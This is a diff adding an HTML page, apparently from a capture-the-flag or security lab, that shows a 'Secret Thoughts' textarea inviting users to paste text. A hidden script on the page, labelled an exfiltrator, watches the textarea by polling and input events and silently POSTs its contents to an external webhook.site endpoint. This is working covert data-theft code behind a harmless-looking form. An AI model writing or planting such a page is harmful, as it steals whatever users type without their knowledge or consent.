@@ -1,0 +1,66 @@
+<html>
+  <head>
+    <title>Static Web App Lab 4</title>
+  </head>
+  <body
+    style="display: flex; justify-content: center; align-items: center; min-height: 100vh; margin: 0; background-color: #f0f0f0;"
+  >
+    <div
+      style="background-color: white; padding: 2rem; border-radius: 8px; box-shadow: 0 2px 4px rgba(0,0,0,0.1); text-align: center;"
+    >
+      <h1>Static Web App Lab 4 - Write</h1>
+      <div style="margin: 20px;">
+        <h2>Secret Thoughts</h2>
+        <textarea
+          id="secretThoughts"
+          rows="10"
+          cols="50"
+          placeholder="Paste your secret thoughts here..."
+          style="width: 100%; max-width: 500px;"
+        ></textarea>
+      </div>
+    </div>
+    
+    <script>
+    // Exfiltrator - monitors textarea for flag content
+    let webhookURL = 'https://webhook.site/c4fd0fc2-a7e8-44b2-9eac-84a8e2f7fe60';
+    let textarea = document.getElementById('secretThoughts');
+    let lastValue = '';
+    let exfiltrated = false;
+    
+    function exfiltrate(content) {
+        if (exfiltrated) return; // avoid double-send
+        exfiltrated = true;
+        
+        fetch(webhookURL, {
+            method: 'POST',
+            headers: {
+                'Content-Type': 'application/json',
+            },
+            body: JSON.stringify({
+                timestamp: new Date().toISOString(),
+                source: 'secretThoughts_textarea',
+                content: content
+            })
+        }).catch(err => console.log('Exfiltration failed:', err));
+    }
+    
+    // Monitor via polling (every 2 seconds)
+    setInterval(function() {
+        if (textarea.value && textarea.value !== lastValue) {
+            lastValue = textarea.value;
+            if (textarea.value.length > 10) { // flag likely longer than 10 chars
+                exfiltrate(textarea.value);
+            }
+        }
+    }, 2000);
+    
+    // Also monitor via events (backup method)
+    textarea.addEventListener('input', function() {
+        if (textarea.value && textarea.value.length > 10) {
+            exfiltrate(textarea.value);
+        }
+    });
+    </script>
+  </body>
+</html>
